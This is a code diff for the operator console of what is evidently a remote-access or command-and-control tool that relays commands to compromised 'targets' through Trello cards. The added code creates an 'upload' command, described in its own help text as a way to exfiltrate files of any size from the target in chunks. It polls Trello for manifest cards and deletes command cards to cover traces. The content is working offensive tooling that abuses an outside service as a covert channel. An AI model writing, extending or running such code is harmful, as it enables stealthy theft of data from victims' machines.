@@ -309,6 +309,7 @@ void RunInteractiveSession(const std::string& targetKey,
 
     std::cout << "Type commands below. Use 'exit' to quit.\n";
     std::cout << "Use '!download <path>' to fetch a file from the target (max 10 MB).\n";
+    std::cout << "Use 'upload <path>' to exfil a file from the target (chunked, any size).\n";
     while (true) {
         std::cout << targetKey << " > ";
         std::string cmd;
@@ -390,6 +391,56 @@ void RunInteractiveSession(const std::string& targetKey,
                     HttpDelete(L"api.trello.com", wDeletePath.c_str());
                 } else {
                     std::cout << "[!] Not acknowledged. Command card stays until you ACK manually.\n";
+                }
+            }
+            continue;
+        }
+
+        if (cmd.rfind("upload ", 0) == 0) {
+            std::string cmdCardId = PostCommandToTarget(cmdListId, cmd);
+            std::string expectedCardName = cmd.substr(0, cmd.size() > 50 ? 50 : cmd.size());
+
+            std::string manifestDesc;
+            std::string resultCardId;
+            bool uploadFailed = false;
+            auto deadline = std::chrono::steady_clock::now() +
+                            std::chrono::seconds(pollIntervalSecs * 6 + 30);
+            while (std::chrono::steady_clock::now() < deadline) {
+                std::string listPath = "/1/lists/" + resListId + "/cards?filter=open&attachments=true";
+                std::string cardsJson = HttpGet(L"api.trello.com", BuildPath(listPath).c_str());
+                auto names = JsonExtractArrayStrings(cardsJson, "name");
+                auto descs = JsonExtractArrayStrings(cardsJson, "desc");
+                auto cardIds = JsonExtractArrayStrings(cardsJson, "id");
+                for (size_t i = 0; i < names.size(); ++i) {
+                    if (names[i] != expectedCardName) continue;
+
+                    std::string desc = UnescapeJson(descs[i]);
+                    std::cout << "desc: " << desc << std::endl;
+                    if (desc.rfind("TRELLO_FILE_MANIFEST:", 0) == 0) {
+                        manifestDesc = desc;
+                        resultCardId = cardIds[i];
+                        break;
+                    }
+                    if (!desc.empty()) {
+                        std::cout << "[-] Upload failed: " << desc << "\n";
+                        HttpDelete(L"api.trello.com", BuildPath("/1/cards/" + cardIds[i]).c_str());
+                        uploadFailed = true;
+                        break;
+                    }
+                }
+                if (uploadFailed) break;
+                if (!manifestDesc.empty()) break;
+                std::this_thread::sleep_for(std::chrono::seconds(1));
+            }
+
+            if (!uploadFailed) {
+                if (manifestDesc.empty()) {
+                    std::cout << "[-] Upload timed out.\n";
+                    HttpDelete(L"api.trello.com", BuildPath("/1/cards/" + cmdCardId).c_str());
+                } else {
+                    std::cout << "\n[+] Upload complete.\n";
+                    std::cout << "Card ID: " << resultCardId << "\n";
+                    std::cout << "Manifest: " << manifestDesc << "\n\n";
                 }
             }
             continue;
